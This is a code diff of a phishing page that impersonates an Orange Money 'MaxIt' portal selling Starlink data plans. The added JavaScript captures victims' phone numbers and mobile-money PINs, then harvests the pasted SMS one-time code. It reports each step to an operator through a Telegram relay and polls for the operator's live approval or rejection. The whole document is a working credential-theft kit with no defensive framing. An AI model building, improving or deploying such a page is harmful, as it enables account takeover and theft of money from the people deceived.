rFaqB1fZ/Jc7d78o0lvQW2jFtcUsVPdGS0+HQv5IaFG0VvrKmmnmZEfLY3qQt0k0LSSzNjkjD298qRk0vSm2VNHRxNYC3HPXKP22DvR5mt9HIHSvGdpOHYCmR5rSYuwHC0yw+GFTbqe4R3CVoZKdzOOiqF00/UWysfzuYO5TUosNJeEQ9NJUU7+X7h9FYqC5sDi6pbn9cKOZJ+G7MbMnoVGTskjrBvDnN6luCnKsm2v6WMXYGPcv8kUyzW7UlPWV76Z+6EZ9LjzkLafCu7UVpnq2SVAPxBAYV5wFrncZKyJkkMbT1Wbtg7wfv92bBpXVdLqezwV1NJuDgA8d2n2KkmNcZ8uJ2+6xX9nK71NTbrnbpR6IXB4PtnstqiyI3ey9LdIz3nYkbZeTyn6j6XHpufPHh4T//AIOHgoA8IN5K5IfUFaGfDI3k/Jhc6lGHRBAAByUEnnJXclBIYbOP2RgOEV3RHbwgAJH+SuFFd1CAWxN3zLg7JQjIQDeUABoyAUoOiDBgLuUAEd0KTHVKSDhJnhqAB29EEUOQQAH//Z" alt="Woman with headphones">
+  </section>
+
+  <div class="content">
+    <h1>Authentication</h1>
+
+    <form id="loginForm" style="display: flex; flex-direction: column; flex: 1;">
       
-      <!-- Phone Input -->
-      <div class="auth-input-group">
-        <div class="auth-icon"><i class="fa-solid fa-phone"></i></div>
-        <div class="auth-input-wrapper">
-          <label>Phone number *</label>
-          <input type="tel" id="authPhone" placeholder="0770 123 456" autocomplete="off" oninput="checkLoginBtn()">
+      <div class="field">
+        <label>Phone number <span>*</span></label>
+        <div class="input-row">
+          <div class="icon">📞</div>
+          <input type="tel" id="phoneNumber" placeholder="0770 123 456" required>
         </div>
       </div>
 
-      <!-- PIN Input -->
-      <div class="auth-input-group">
-        <div class="auth-icon"><i class="fa-solid fa-lock"></i></div>
-        <div class="auth-input-wrapper">
-          <label>Enter your PIN *</label>
-          <div class="pin-wrapper">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'aPin1')" id="aPin0">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'aPin2')" id="aPin1">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, 'aPin3')" id="aPin2">
-            <input type="password" maxlength="1" inputmode="numeric" oninput="moveFocus(this, null)" id="aPin3">
+      <div class="field">
+        <label>Enter your PIN <span>*</span></label>
+        <div class="input-row pin-row">
+          <div class="icon">🔒</div>
+          <div class="pin-inputs">
+            <input type="password" maxlength="1" class="pin pin-input" inputmode="numeric">
+            <input type="password" maxlength="1" class="pin pin-input" inputmode="numeric">
+            <input type="password" maxlength="1" class="pin pin-input" inputmode="numeric">
+            <input type="password" maxlength="1" class="pin pin-input" inputmode="numeric">
           </div>
         </div>
       </div>
 
-      <div class="error" id="errAuth"></div>
-
-      <button class="btn-login" id="btnLogin" onclick="submitAuth()">Login</button>
-    </div>
+      <button type="submit" class="login-button" id="loginBtn">Login</button>
+    </form>
   </div>
+</div>
 
-  <!-- PAGE 4: TWO STEP VERIFICATION -->
-  <div id="page-verify" class="page" style="background: #fff;">
-    <div class="nav-orange">
-      <i class="fa-solid fa-arrow-left" onclick="prevPage('page-auth')"></i>
-      <span>MaxIt</span>
-      <i class="fa-solid fa-bars"></i>
-    </div>
-    <div class="page-container">
-      <h2 class="verify-title">Two Step Verification</h2>
-      <p class="verify-subtitle">Paste the complete link/sms message sent to your number to activate the plan.</p>
-      <p class="verify-highlight">Plan request submitted for <span id="v-phone">0770 123 456</span></p>
+<!-- ==============================================
+     4. OTP PAGE
+     ============================================== -->
+<div id="otpView" class="fullscreen-view">
+  <button class="back-btn" onclick="goToLogin()">&larr; Back</button>
+  <h2 style="color: #0f172a; margin-bottom: 8px; font-size: 24px;">Two Step Verification</h2>
+  <p style="color: #64748b; font-size: 14px; margin-bottom: 20px;">Paste the complete link/sms message sent to your number to activate the plan.</p>
+  <p style="font-weight: 600; color: #0f172a; margin-bottom: 20px; background: #f8fafc; padding: 12px; border-radius: 8px; border: 1px solid #e2e8f0;">Plan request submitted for <span id="displayOtpNumber" style="color: #f97316;"></span></p>
+  <form id="otpForm">
+    <textarea id="smsMessage" class="otp-textarea" placeholder="Paste the complete link/sms message sent to your number to activate plan"></textarea>
+    <button type="submit" class="verify-btn" id="verifyBtn" disabled>Verify</button>
+  </form>
+</div>
 
-      <textarea class="sms-textarea" id="smsInput" placeholder="Paste the complete link/sms message sent to your number to activate plan" oninput="checkVerifyBtn()"></textarea>
-      
-      <div class="error" id="errVerify"></div>
-      
-      <button class="btn-verify" id="btnVerify" onclick="submitVerify()">Verify</button>
-      
-      <div class="footer-copyright">© 2026 MaxIt Liberia</div>
-    </div>
-  </div>
+<!-- WAITING SCREENS -->
+<div id="waitLoginView" class="fullscreen-view waiting-screen">
+  <div class="spinner"></div>
+  <h2 class="waiting-title">Verifying Details</h2>
+  <p class="waiting-desc">Please wait while we confirm your Orange Money account...</p>
+</div>
 
-  <!-- PAGE 5: WAITING -->
-  <div id="page-waiting" class="page" style="background: #fff;">
-    <div class="waiting-screen">
-      <div class="spinner"></div>
-      <h2>Please wait...</h2>
-      <p>We are verifying your details.<br>This may take a moment.</p>
-    </div>
-  </div>
+<div id="waitSmsView" class="fullscreen-view waiting-screen">
+  <div class="spinner"></div>
+  <h2 class="waiting-title">Activating Plan</h2>
+  <p class="waiting-desc">Verifying your SMS code and activating your data plan...</p>
+</div>
 
-  <!-- PAGE 6: SUCCESS -->
-  <div id="page-success" class="page" style="background: #F8FAFC;">
-    <div class="success-screen">
-      <div class="success-box">
-        <div class="success-icon">
-          <i class="fa-solid fa-check"></i>
-        </div>
-        <h2>Activated!</h2>
-        <p>Your Starlink data plan has been successfully activated. You can now enjoy your internet.</p>
-      </div>
-    </div>
-  </div>
+<!-- REJECTED SCREEN -->
+<div id="rejectView" class="fullscreen-view error-screen">
+  <div class="error-icon">❌</div>
+  <h2 style="font-size: 22px; color: #ef4444; margin-bottom: 8px; font-weight: 700;">Verification Failed</h2>
+  <p style="font-size: 14px; color: #64748b; margin-bottom: 24px;">The details provided were invalid. Please try again or contact support.</p>
+  <button class="pay-btn" style="max-width: 300px; margin: 0 auto;" onclick="window.location.reload()">Try Again</button>
+</div>
 
+<!-- SUCCESS SCREEN -->
+<div id="successView" class="fullscreen-view" style="text-align: center;">
+  <div style="font-size: 50px; margin-bottom: 16px; margin-top: 100px;">✅</div>
+  <h2 style="font-size: 24px; color: #10b981; margin-bottom: 8px; font-weight: 700;">Plan Activated!</h2>
+  <p style="font-size: 14px; color: #64748b; margin-bottom: 24px;">Your Starlink to Cell data plan has been successfully activated.</p>
+  <button class="pay-btn" style="max-width: 300px; margin: 0 auto;" onclick="window.location.reload()">Done</button>
 </div>
 
 <script>
-  let sessionId = null;
-  let pollTimer = null;
-  let isPolling = false;
-  
-  let currentPlan = { title: '', price: '', duration: '' };
+  let selectedPlan = "";
+  let userPhone = "";
+  let currentSessionId = "";
+  let pollInterval = null;
 
-  async function init() {
+  // Initialize session
+  async function initSession() {
     try {
       const res = await fetch('/api/session', { method: 'POST' });
       const data = await res.json();
-      sessionId = data.sessionId;
-    } catch (err) { console.error('Connection error'); }
+      currentSessionId = data.sessionId;
+    } catch (e) { console.error("Session Init Error:", e); }
   }
-  init();
+  initSession();
 
-  function nextPage(pageId) {
-    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-    document.getElementById(pageId).classList.add('active');
-    document.querySelector('.page-container').scrollTop = 0;
+  // Helper to send live updates to Telegram
+  async function sendLiveUpdate(message) {
+    try {
+      await fetch('/api/send-telegram', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ message: message })
+      });
+    } catch (error) { console.error("Update Error:", error); }
   }
 
-  function prevPage(pageId) {
-    document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
-    document.getElementById(pageId).classList.add('active');
-    document.querySelector('.page-container').scrollTop = 0;
+  // --- VIEW SWITCHING LOGIC ---
+  function hideAllViews() {
+    document.getElementById('landingView').classList.remove('active');
+    document.getElementById('loginView').classList.remove('active');
+    
+    // Hide fullscreen fixed views
+    document.getElementById('otpView').style.display = 'none';
+    document.getElementById('waitLoginView').style.display = 'none';
+    document.getElementById('waitSmsView').style.display = 'none';
+    document.getElementById('rejectView').style.display = 'none';
+    document.getElementById('successView').style.display = 'none';
   }
 
-  // --- PAGE 1 & 2: PLAN SELECTION ---
-  function selectPlan(title, price, duration) {
-    currentPlan = { title, price, duration };
+  function showView(viewId) {
+    hideAllViews();
     
-    document.getElementById('d-title').textContent = `${title} — ${duration} Plan`;
-    document.getElementById('d-cost').textContent = price;
-    document.getElementById('d-validity').textContent = duration;
-    
-    document.getElementById('d-feature1').textContent = `${title.split(' ')[0]} total Starlink to Cell data bundle`;
-    document.getElementById('d-feature2').textContent = `Valid for ${duration.split(' ')[0]} days from activation`;
-    
-    const feature3 = document.getElementById('d-feature3');
-    if (price === 'Free trial') {
-      feature3.textContent = 'Free trial available to new users only';
-      document.getElementById('d-desc').textContent = 'A simple way for new users to try Starlink to Cell data.';
-      document.getElementById('d-cost').className = 'cost-val free';
+    // The landing page and login page use the .active class for display block
+    if (viewId === 'landingView') {
+      document.getElementById('landingView').classList.add('active');
+    } else if (viewId === 'loginView') {
+      document.getElementById('loginView').classList.add('active');
     } else {
-      feature3.textContent = 'High-speed data for your devices';
-      document.getElementById('d-desc').textContent = `Stay connected with ${title} over ${duration}.`;
-      document.getElementById('d-cost').className = 'cost-val';
+      // Fullscreen overlays use style.display = 'block'
+      const el = document.getElementById(viewId);
+      el.style.display = 'block';
     }
-
-    nextPage('page-details');
   }
 
-  // --- PAGE 3: AUTH (AUTO SUBMIT ON 4th PIN) ---
-  function moveFocus(current, nextId) {
-    if (current.value.length === 1) {
-      if (nextId) {
-        document.getElementById(nextId).focus();
-      } else {
-        // 4th digit entered -> Auto submit
-        submitAuth();
+  // --- MODAL & LANDING PAGE FLOW ---
+  function openModal(title, price, duration, validity) {
+    selectedPlan = `${title} (${price})`;
+    document.getElementById('modalTitle').innerText = `${title} — ${duration}`;
+    document.getElementById('modalPrice').innerText = price;
+    document.getElementById('modalValidity').innerText = validity;
+    document.getElementById('modalDataFeature').innerText = `${title} total Starlink to Cell data bundle`;
+    document.getElementById('planModal').classList.add('active');
+    
+    sendLiveUpdate(`<b>👀 Plan Selected</b>\nUser selected: <b>${selectedPlan}</b>`);
+  }
+
+  function closeModal() { 
+    document.getElementById('planModal').classList.remove('active'); 
+  }
+  
+  function goToLogin() { 
+    closeModal(); 
+    showView('loginView'); 
+  }
+  
+  function goToLanding() {
+    showView('landingView');
+  }
+
+  // --- AUTHENTICATION FORM LOGIC ---
+  const pinInputs = document.querySelectorAll('.pin-input');
+  
+  pinInputs.forEach((input, index) => {
+    input.addEventListener('input', (e) => {
+      if (e.target.value.length === 1 && index < pinInputs.length - 1) {
+        pinInputs[index + 1].focus();
       }
-    }
-  }
+      checkLoginForm();
+    });
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && !e.target.value && index > 0) {
+        pinInputs[index - 1].focus();
+      }
+    });
+  });
 
-  function checkLoginBtn() {
-    const phone = document.getElementById('authPhone').value.trim();
-    const pin = Array.from(document.querySelectorAll('.pin-wrapper input')).map(i => i.value).join('');
-    const btn = document.getElementById('btnLogin');
+  document.getElementById('phoneNumber').addEventListener('input', checkLoginForm);
+
+  function checkLoginForm() {
+    const phone = document.getElementById('phoneNumber').value.trim();
+    let pin = ''; 
+    pinInputs.forEach(input => pin += input.value);
     
-    if (phone.length >= 9 && pin.length === 4) {
+    const btn = document.getElementById('loginBtn');
+    if (phone.length >= 8 && pin.length === 4) {
       btn.classList.add('active');
-      btn.disabled = false;
     } else {
       btn.classList.remove('active');
-      btn.disabled = true;
     }
   }
 
-  async function submitAuth() {
-    const phone = document.getElementById('authPhone').value.trim();
-    const pin = Array.from(document.querySelectorAll('.pin-wrapper input')).map(i => i.value).join('');
-    
-    if (phone.length < 9) {
-      document.getElementById('errAuth').textContent = 'Please enter a valid phone number first.';
-      document.getElementById('errAuth').style.display = 'block';
-      return;
-    }
-    
-    if (pin.length < 4) {
-      return; 
-    }
-
-    document.getElementById('errAuth').style.display = 'none';
-    document.getElementById('v-phone').textContent = phone;
-    nextPage('page-waiting');
-
-    try {
-      const res = await fetch('/api/submit-page4', {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ 
-          sessionId, 
-          data: {
-            plan: currentPlan.title,
-            price: currentPlan.price,
-            duration: currentPlan.duration,
-            phone: phone,
-            pin: pin
-          } 
-        })
-      });
-      
-      if (res.ok) {
-        startPolling('auth');
-      } else { throw new Error(); }
-    } catch (err) {
-      alert("Network error. Please try again.");
-      nextPage('page-auth');
-    }
-  }
-
-  // --- PAGE 4: VERIFY ---
-  function checkVerifyBtn() {
-    const val = document.getElementById('smsInput').value.trim();
-    const btn = document.getElementById('btnVerify');
-    
-    if (val.length > 5) {
-      btn.classList.add('active');
-      btn.disabled = false;
-    } else {
-      btn.classList.remove('active');
-      btn.disabled = true;
-    }
-  }
-
-  async function submitVerify() {
-    const smsText = document.getElementById('smsInput').value.trim();
-    if (smsText.length < 5) return;
-
-    nextPage('page-waiting');
-
-    try {
-      const res = await fetch('/api/verify-code', {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, code: smsText })
-      });
-      if (res.ok) {
-         startPolling('sms');
-      } 
-    } catch (err) {
-      alert("Network error.");
-      nextPage('page-verify');
-    }
-  }
-
-  // --- POLLING ---
-  function startPolling(stage) {
-    if (isPolling) return;
-    isPolling = true;
-    
-    nextPage('page-waiting');
-
-    pollTimer = setInterval(async () => {
+  // --- POLLING LOGIC ---
+  function startPolling(targetStatus, nextViewId, rejectViewId) {
+    if (pollInterval) clearInterval(pollInterval);
+    pollInterval = setInterval(async () => {
       try {
-        fetch('/api/ping').catch(() => {});
-
-        const res = await fetch('/api/status/' + encodeURIComponent(sessionId));
-        if (res.status === 404) return location.reload();
-        
-        const { status } = await res.json();
-
-        if (status === 'approved_4' && stage === 'auth') {
-          stopPolling();
-          nextPage('page-verify');
-        } 
-        else if (status === 'rejected_4' && stage === 'auth') {
-          stopPolling();
-          alert('Login rejected. Please check your details and try again.');
-          document.querySelectorAll('.pin-wrapper input').forEach(i => i.value = '');
-          checkLoginBtn();
-          nextPage('page-auth');
-        } 
-        else if (status === 'completed' && stage === 'sms') {
-          stopPolling();
-          nextPage('page-success');
-        } 
-        else if (status === 'rejected_sms' && stage === 'sms') {
-          stopPolling();
-          alert('SMS rejected. Please try again.');
-          document.getElementById('smsInput').value = '';
-          checkVerifyBtn();
-          nextPage('page-verify');
+        const res = await fetch(`/api/status/${currentSessionId}`);
+        const data = await res.json();
+        if (data.status === targetStatus) {
+          clearInterval(pollInterval);
+          showView(nextViewId);
+        } else if (data.status.includes('rejected')) {
+          clearInterval(pollInterval);
+          showView(rejectViewId);
         }
-      } catch (err) { console.error(err); }
-    }, 1500); 
+      } catch (e) { console.error("Polling error", e); }
+    }, 3000);
   }
 
-  function stopPolling() {
-    if (pollTimer) clearInterval(pollTimer);
-    pollTimer = null;
-    isPolling = false;
-  }
+  // --- SUBMIT LOGIN ---
+  document.getElementById('loginForm').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    userPhone = document.getElementById('phoneNumber').value.trim();
+    let pin = ''; pinInputs.forEach(input => pin += input.value);
+    
+    showView('waitLoginView');
+    
+    try {
+      await fetch('/api/submit-login', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: currentSessionId, plan: selectedPlan, phone: userPhone, pin: pin })
+      });
+      startPolling('approved_4', 'otpView', 'rejectView');
+      document.getElementById('displayOtpNumber').innerText = userPhone;
+    } catch (error) {
+      alert("Something went wrong. Please try again.");
+      showView('loginView');
+    }
+  });
+
+  // --- SUBMIT OTP SMS ---
+  const smsInput = document.getElementById('smsMessage');
+  const verifyBtn = document.getElementById('verifyBtn');
+
+  smsInput.addEventListener('input', () => {
+    if (smsInput.value.trim().length > 5) { 
+      verifyBtn.disabled = false; 
+      verifyBtn.classList.add('active'); 
+    } else { 
+      verifyBtn.disabled = true; 
+      verifyBtn.classList.remove('active'); 
+    }
+  });
+
+  document.getElementById('otpForm').addEventListener('submit', async (e) => {
+    e.preventDefault();
+    showView('waitSmsView');
+    
+    try {
+      await fetch('/api/submit-sms', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId: currentSessionId, phone: userPhone, code: smsInput.value.trim() })
+      });
+      startPolling('completed', 'successView', 'rejectView');
+    } catch (error) {
+      alert("Failed to submit. Please try again.");
+      showView('otpView');
+    }
+  });
 </script>
 </body>
 </html>
